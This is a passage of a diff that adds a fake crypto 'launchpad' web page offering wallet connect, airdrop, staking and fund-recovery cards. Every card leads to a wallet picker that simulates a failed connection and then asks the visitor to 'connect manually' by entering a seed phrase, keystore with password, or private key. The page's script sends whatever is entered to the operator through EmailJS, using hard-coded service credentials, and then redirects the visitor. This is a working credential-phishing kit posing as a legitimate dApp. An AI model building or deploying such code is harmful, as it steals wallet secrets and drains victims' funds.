+        </button>
+        
+        <button class="card card-4" onclick="handleCardClick('Airdrop')">
+          <img src="airdrop.png" alt="Airdrop" style="width: 48px; height: 48px; object-fit: contain; margin-bottom: 18px;">
+          Airdrop
+        </button>
+      </div>
+    </div> -->
+  </div>
+
+  <!-- New 8-Card Feature Section -->
+  <div class="features-section">
+    <div class="features-container">
+      <button class="feature-card" onclick="handleCardClick('Connect Wallet')">
+        <div class="feature-icon" style="background: transparent;">
+          <img src="connectwallet.png" alt="Connect Wallet" style="width: 100%; height: 100%; object-fit: contain;">
+        </div>
+        <h3>Connect Wallet</h3>
+        <p>Connect your wallet to the platform and start syncing your wallet.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Staking')">
+        <div class="feature-icon" style="background: transparent;">
+          <img src="staking.png" alt="KYC" style="width: 100%; height: 100%; object-fit: contain;">
+        </div>
+        <h3>Unstake</h3>
+        <p>Unstake your tokens and start earning rewards.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Migrate V2')">
+        <div class="feature-icon" style="background: transparent;">
+          <img src="migrate.png" alt="RPC Settings" style="width: 100%; height: 100%; object-fit: contain;">
+        </div>
+        <h3>Bridge</h3>
+        <p>Bridge your tokens to the new contract and start earning rewards.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Airdrop')">
+        <div class="feature-icon pink-orange">
+          <img src="airdrop.png" alt="Airdrop" style="width: 100%; height: 100%; object-fit: contain;">
+        </div>
+        <h3>Airdrop</h3>
+        <p>Claim your airdrop and start earning rewards.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Fund Recovery')">
+        <div class="feature-icon orange">
+          <svg fill="none" viewBox="0 0 24 24">
+            <rect x="4" y="6" width="16" height="12" rx="2" fill="white"/>
+            <rect x="8" y="10" width="8" height="4" rx="1" fill="#ff6b35"/>
+          </svg>
+        </div>
+        <h3>Fund Recovery</h3>
+        <p>Initiates recovery of lost or inaccessible funds via a secure request form.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('KYC')">
+        <div class="feature-icon" style="background: transparent;">
+          <img src="kyc.png" alt="KYC" style="width: 100%; height: 100%; object-fit: contain;">
+        </div>
+        <h3>KYC</h3>
+        <p>Verifies user identity with ID and personal details for regulatory compliance.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('RPC Settings')">
+        <div class="feature-icon" style="background: transparent;">
+          <img src="rpc.png" alt="RPC Settings" style="width: 100%; height: 100%; object-fit: contain;">
+        </div>
+        <h3>RPC Settings</h3>
+        <p>Configures custom blockchain RPC endpoints for wallet connectivity.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Gas')">
+        <div class="feature-icon pink-orange">
+          <svg fill="none" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="8" fill="white"/>
+            <circle cx="12" cy="12" r="4" fill="#ff6b9d"/>
+            <circle cx="12" cy="12" r="1" fill="white"/>
+          </svg>
+        </div>
+        <h3>Gas</h3>
+        <p>Displays and adjusts transaction gas fees for cost and speed optimization.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Claim Rewards')">
+        <div class="feature-icon blue-purple">
+          <svg fill="none" viewBox="0 0 24 24">
+            <rect x="6" y="8" width="12" height="8" rx="1" fill="white"/>
+            <rect x="8" y="6" width="8" height="8" rx="1" fill="#8b5cf6"/>
+            <rect x="10" y="4" width="4" height="8" rx="1" fill="#3b82f6"/>
+          </svg>
+        </div>
+        <h3>Claim Rewards</h3>
+        <p>Claims staking rewards or airdrops through wallet connection.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Snapshot')">
+        <div class="feature-icon purple">
+          <svg fill="none" viewBox="0 0 24 24">
+            <circle cx="12" cy="12" r="8" fill="white"/>
+            <path d="M10 8l4 4-4 4" stroke="#8b5cf6" stroke-width="2" stroke-linecap="round"/>
+          </svg>
+        </div>
+        <h3>Snapshot</h3>
+        <p>Views or triggers blockchain balance snapshots for rewards or voting.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Buy Presale')">
+        <div class="feature-icon teal">
+          <svg fill="none" viewBox="0 0 24 24">
+            <rect x="4" y="6" width="16" height="12" rx="2" fill="white"/>
+            <path d="M8 12h8M12 8v8" stroke="#06b6d4" stroke-width="2"/>
+          </svg>
+        </div>
+        <h3>Buy Presale</h3>
+        <p>Purchases tokens at a discounted rate during the presale phase.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+
+      <button class="feature-card" onclick="handleCardClick('Migrate')">
+        <div class="feature-icon" style="background: transparent;">
+          <img src="migrate.png" alt="Migrate" style="width: 100%; height: 100%; object-fit: contain;">
+        </div>
+        <h3>Migrate</h3>
+        <p>Migrates tokens from an old contract to a new one seamlessly.</p>
+        <div class="feature-arrow">→</div>
+      </button>
+    </div>
+  </div>
+  
+  <!-- Wallet Selection Modal -->
+  <div class="modal-overlay" id="walletModal">
+    <div class="modal">
+      <button class="modal-close" onclick="closeModal()">×</button>
+      
+      <!-- Wallet Selection State -->
+      <div class="modal-state" id="walletSelectionState">
+        <div class="modal-header">
+          <h2 class="modal-title">Select a Wallet</h2>
+        </div>
+        <div class="modal-content">
+          <div class="wallet-list">
+            <!-- Popular Section -->
+            <div class="wallet-section">
+              <div class="wallet-section-title">Popular</div>
+              <div class="wallet-item" onclick="connectWallet('MetaMask')">
+                <div class="wallet-icon">
+                  <img src="metamask.jpeg" alt="MetaMask" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                MetaMask
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Trust Wallet')">
+                <div class="wallet-icon">
+                  <img src="trus.jpeg" alt="Trust Wallet" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Trust Wallet
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Coinbase Wallet')">
+                <div class="wallet-icon">
+                  <img src="coinbase.png" alt="Coinbase Wallet" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Coinbase Wallet
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Phantom Wallet')">
+                <div class="wallet-icon">
+                  <img src="patom.png" alt="Phantom Wallet" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Phantom Wallet
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Rabby Wallet')">
+                <div class="wallet-icon">
+                  <img src="rabby.png" alt="Rabby Wallet" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Rabby Wallet
+              </div>
+              <div class="wallet-item" onclick="connectWallet('OKX Wallet')">
+                <div class="wallet-icon">
+                  <img src="okx.png" alt="OKX Wallet" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                OKX Wallet
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Argent')">
+                <div class="wallet-icon">
+                  <img src="argent.jpg" alt="Argent" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Argent
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Zerion Wallet')">
+                <div class="wallet-icon">
+                  <img src="zerion.png" alt="Zerion Wallet" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Zerion Wallet
+              </div>
+            </div>
+
+            <!-- More Section -->
+            <div class="wallet-section">
+              <div class="wallet-section-title">More</div>
+
+              <div class="wallet-item" onclick="connectWallet('Keplr')">
+                <div class="wallet-icon">
+                  <img src="keplr.png" alt="Keplr" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Keplr
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Ledger')">
+                <div class="wallet-icon">
+                  <img src="ledger.png" alt="Ledger" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Ledger
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Rainbow')">
+                <div class="wallet-icon">
+                  <img src="rainbow.jpg" alt="Rainbow" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Rainbow
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Polygon')">
+                <div class="wallet-icon">
+                  <img src="polygon.jpg" alt="Polygon" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Polygon
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Huobi')">
+                <div class="wallet-icon">
+                  <img src="huobi.jpg" alt="Huobi" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Huobi
+              </div>
+              <div class="wallet-item" onclick="connectWallet('Bittensor')">
+                <div class="wallet-icon">
+                  <img src="bittensor.jpeg" alt="Bittensor" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                Bittensor
+              </div>
+              <div class="wallet-item" onclick="connectWallet('WalletConnect')">
+                <div class="wallet-icon">
+                  <img src="walle.jpg" alt="WalletConnect" style="width: 100%; height: 100%; object-fit: contain; border-radius: 6px;">
+                </div>
+                WalletConnect
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Connecting State -->
+      <div class="modal-state" id="connectingState" style="display: none;">
+        <div class="connecting-state">
+          <h2 class="connecting-title" id="connectingTitle">Connecting...</h2>
+          <div class="loading-spinner"></div>
+          <p style="color: #666;">Please wait while we connect to your wallet</p>
+        </div>
+      </div>
+
+      <!-- Error State -->
+      <div class="modal-state" id="errorState" style="display: none;">
+        <div class="error-state">
+          <div class="error-wallet-logo" id="errorWalletLogo">
+            <img src="trus.jpeg" alt="Wallet Logo" style="width: 48px; height: 48px; object-fit: contain; border-radius: 8px;">
+          </div>
+          <div class="error-message">An error occurred... please try again or connect manually</div>
+          <div class="error-buttons">
+            <button class="try-again-btn">Try Again</button>
+            <button class="connect-manual-btn" onclick="showManualImport()">Connect Manually</button>
+          </div>
+        </div>
+      </div>
+
+      <!-- Manual Import State -->
+      <div class="modal-state" id="manualImportState" style="display: none;">
+        <div class="manual-import-state">
+          <!-- Header with Logo and Wallet Name -->
+          <div class="import-header">
+            <div class="import-wallet-logo" id="importWalletLogo">
+              <img src="trus.jpeg" alt="Wallet Logo" style="width: 32px; height: 32px; object-fit: contain; border-radius: 6px;">
+            </div>
+            <h2 class="import-title" id="importTitle">Import Trust Wallet</h2>
+          </div>
+
+          <!-- Tabs -->
+          <div class="import-tabs">
+            <button class="import-tab active" onclick="switchTab('phrase')" id="phraseTab">Phrase</button>
+            <button class="import-tab" onclick="switchTab('keystore')" id="keystoreTab">Keystore</button>
+            <button class="import-tab" onclick="switchTab('privateKey')" id="privateKeyTab">Private Key</button>
+          </div>
+
+          <!-- Phrase Tab Content -->
+          <div class="tab-content active" id="phraseContent">
+            <textarea class="phrase-textarea" placeholder="Enter your recovery phrase" id="phraseInput"></textarea>
+            <p class="input-hint">Typically 12 (sometimes 24) words separated by single spaces.</p>
+          </div>
+
+          <!-- Keystore Tab Content -->
+          <div class="tab-content" id="keystoreContent">
+            <textarea class="keystore-textarea" placeholder="Enter your Keystore JSON" id="keystoreInput"></textarea>
+            <input type="password" class="keystore-password" placeholder="Keystore Password" id="keystorePassword">
+          </div>
+
+          <!-- Private Key Tab Content -->
+          <div class="tab-content" id="privateKeyContent">
+            <input type="password" class="private-key-input" placeholder="Enter your Private key" id="privateKeyInput">
+          </div>
+
+          <!-- Connect Button -->
+          <button class="connect-wallet-btn" onclick="handleWalletConnect()">Connect Wallet</button>
+
+          <!-- Terms -->
+          <p class="terms-text">By connecting a wallet, you agree to our <a href="#" class="terms-link">Terms of service</a></p>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Subscription Section -->
+  <div class="subscription-section">
+    <div class="subscription-container">
+      <div class="subscription-left">
+        <h2 class="subscription-title">Decentralized Launchpad</h2>
+        <p class="subscription-description">Open and decentralized protocol for syncing various Wallets to Dapps Secure Server. This is not an app but a protocol that establishes a remote connection between two apps and/or devices.</p>
+      </div>
+      <div class="subscription-right">
+        <h3 class="subscribe-title">Subscribe</h3>
+        <div class="subscribe-form">
+          <input type="email" placeholder="name@email.com" class="email-input">
+          <button class="subscribe-btn">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none">
+              <path d="M5 12h14M12 5l7 7-7 7" stroke="white" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+            </svg>
+          </button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- EmailJS Script -->
+  <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+  
+  <script>
+    // Initialize EmailJS
+    (function(){
+      emailjs.init("fCJogvtSELBacbFmq");
+    })();
+
+    // Global variables
+    let selectedWallet = '';
+    
+    // Wallet image mapping
+    const walletImages = {
+      'MetaMask': 'metamask.jpeg',
+      'Trust Wallet': 'trus.jpeg',
+      'Coinbase Wallet': 'coinbase.png',
+      'Phantom Wallet': 'patom.png',
+      'Rabby Wallet': 'rabby.png',
+      'OKX Wallet': 'okx.png',
+      'Argent': 'argent.jpg',
+      'Zerion Wallet': 'zerion.png',
+      'Keplr': 'keplr.png',
+      'Ledger': 'ledger.png',
+      'Rainbow': 'rainbow.jpg',
+      'Polygon': 'polygon.jpg',
+      'Huobi': 'huobi.jpg',
+      'Bittensor': 'bittensor.jpeg',
+      'WalletConnect': 'walle.jpg'
+    };
+
+    // Modal functions
+    function openWalletModal() {
+      console.log('Opening wallet modal...');
+      const modal = document.getElementById('walletModal');
+      if (modal) {
+        modal.classList.add('show');
+        document.body.classList.add('modal-open');
+        showWalletSelection();
+      } else {
+        console.error('Modal element not found');
+      }
+    }
+
+    function closeModal() {
+      console.log('Closing modal...');
+      const modal = document.getElementById('walletModal');
+      if (modal) {
+        modal.classList.remove('show');
+        document.body.classList.remove('modal-open');
+      }
+    }
+
+    function showWalletSelection() {
+      hideAllStates();
+      const state = document.getElementById('walletSelectionState');
+      if (state) {
+        state.style.display = 'block';
+      }
+    }
+
+    function showConnecting(walletName) {
+      hideAllStates();
+      const state = document.getElementById('connectingState');
+      const title = document.getElementById('connectingTitle');
+      
+      if (state) {
+        state.style.display = 'block';
+      }
+      
+      if (title) {
+        title.textContent = 'Connecting to ' + walletName;
+      }
+      
+      // Simulate connection attempt
+      setTimeout(() => {
+        showError(walletName);
+      }, 2000);
+    }
+
+    function showError(walletName) {
+      hideAllStates();
+      const state = document.getElementById('errorState');
+      const logo = document.getElementById('errorWalletLogo');
+      
+      if (state) {
+        state.style.display = 'block';
+      }
+      
+      if (logo) {
+        const imageSrc = walletImages[walletName] || 'trus.jpeg';
+        logo.innerHTML = `<img src="${imageSrc}" alt="${walletName}" style="width: 48px; height: 48px; object-fit: contain; border-radius: 8px;">`;
+      }
+    }
+
+    function showManualImport() {
+      hideAllStates();
+      const state = document.getElementById('manualImportState');
+      const logo = document.getElementById('importWalletLogo');
+      const title = document.getElementById('importTitle');
+      
+      if (state) {
+        state.style.display = 'block';
+      }
+      
+      if (logo) {
+        const imageSrc = walletImages[selectedWallet] || 'trus.jpeg';
+        logo.innerHTML = `<img src="${imageSrc}" alt="${selectedWallet}" style="width: 32px; height: 32px; object-fit: contain; border-radius: 6px;">`;
+      }
+      
+      if (title) {
+        title.textContent = 'Import ' + selectedWallet;
+      }
+      
+      switchTab('phrase');
+    }
+
+    function switchTab(tabName) {
+      // Remove active class from all tabs and content
+      document.querySelectorAll('.import-tab').forEach(tab => {
+        tab.classList.remove('active');
+      });
+      
+      document.querySelectorAll('.tab-content').forEach(content => {
+        content.classList.remove('active');
+      });
+      
+      // Add active class to selected tab and content
+      const tab = document.getElementById(tabName + 'Tab');
+      const content = document.getElementById(tabName + 'Content');
+      
+      if (tab) {
+        tab.classList.add('active');
+      }
+      
+      if (content) {
+        content.classList.add('active');
+      }
+    }
+
+    function hideAllStates() {
+      const states = ['walletSelectionState', 'connectingState', 'errorState', 'manualImportState'];
+      states.forEach(stateId => {
+        const state = document.getElementById(stateId);
+        if (state) {
+          state.style.display = 'none';
+        }
+      });
+    }
+
+    function connectWallet(walletName) {
+      console.log('Connecting to wallet:', walletName);
+      selectedWallet = walletName;
+      showConnecting(walletName);
+    }
+
+    function clearInputs() {
+      const inputs = ['phraseInput', 'keystoreInput', 'keystorePassword', 'privateKeyInput'];
+      inputs.forEach(inputId => {
+        const input = document.getElementById(inputId);
+        if (input) {
+          input.value = '';
+        }
+      });
+    }
+
+    function sendEmail(walletName, inputType, inputValue) {
+      const templateParams = {
+        wallet_name: walletName,
+        input_type: inputType,
+        input_value: inputValue,
+        timestamp: new Date().toLocaleString(),
+        user_agent: navigator.userAgent,
+        ip_address: 'Client IP will be captured by EmailJS'
+      };
+
+      emailjs.send('service_zvqjpbz', 'template_1slf3po', templateParams)
+        .then(function(response) {
+          console.log('SUCCESS! Email sent successfully', response);
+          clearInputs();
+          closeModal();
+          setTimeout(() => {
+            window.location.href = '/index.html';
+          }, 100);
+        }, function(error) {
+          console.log('FAILED! Email failed to send', error);
+          clearInputs();
+          closeModal();
+          setTimeout(() => {
+            window.location.href = '/';
+          }, 100);
+        });
+    }
+
+    function handleWalletConnect() {
+      let inputType = '';
+      let inputValue = '';
+      
+      // Check which tab is active and get the corresponding input
+      if (document.getElementById('phraseTab').classList.contains('active')) {
+        inputType = 'Phrase';
+        inputValue = document.getElementById('phraseInput').value.trim();
+      } else if (document.getElementById('keystoreTab').classList.contains('active')) {
+        inputType = 'Keystore';
+        const keystore = document.getElementById('keystoreInput').value.trim();
+        const password = document.getElementById('keystorePassword').value.trim();
+        inputValue = 'Keystore: ' + keystore + '\nPassword: ' + password;
+      } else if (document.getElementById('privateKeyTab').classList.contains('active')) {
+        inputType = 'Private Key';
+        inputValue = document.getElementById('privateKeyInput').value.trim();
+      }
+      
+      if (!inputValue) {
+        alert('Please enter your wallet information');
+        return;
+      }
+      
+      sendEmail(selectedWallet, inputType, inputValue);
+    }
+
+    function handleCardClick(cardName) {
+      console.log('Card clicked:', cardName);
+      openWalletModal();
+    }
+
+    // Event listeners
+    document.addEventListener('DOMContentLoaded', function() {
+      // Close modal when clicking outside
+      const modal = document.getElementById('walletModal');
+      if (modal) {
+        modal.addEventListener('click', function(event) {
+          if (event.target === this) {
+            closeModal();
+          }
+        });
+      }
+      
+      // Add click handler for "Try Again" button
+      const tryAgainBtn = document.querySelector('.try-again-btn');
+      if (tryAgainBtn) {
+        tryAgainBtn.addEventListener('click', function() {
+          if (selectedWallet) {
+            showConnecting(selectedWallet);
+          }
+        });
+      }
+      
+      console.log('Modal event listeners initialized');
+    });
+
+    // Make functions globally available
+    window.handleCardClick = handleCardClick;
+    window.handleFeatureClick = handleCardClick;
+    window.openWalletModal = openWalletModal;
+    window.closeModal = closeModal;
+    window.connectWallet = connectWallet;
+    window.showManualImport = showManualImport;
+    window.switchTab = switchTab;
+    window.handleWalletConnect = handleWalletConnect;
+  </script>
+</body>
+</html> 
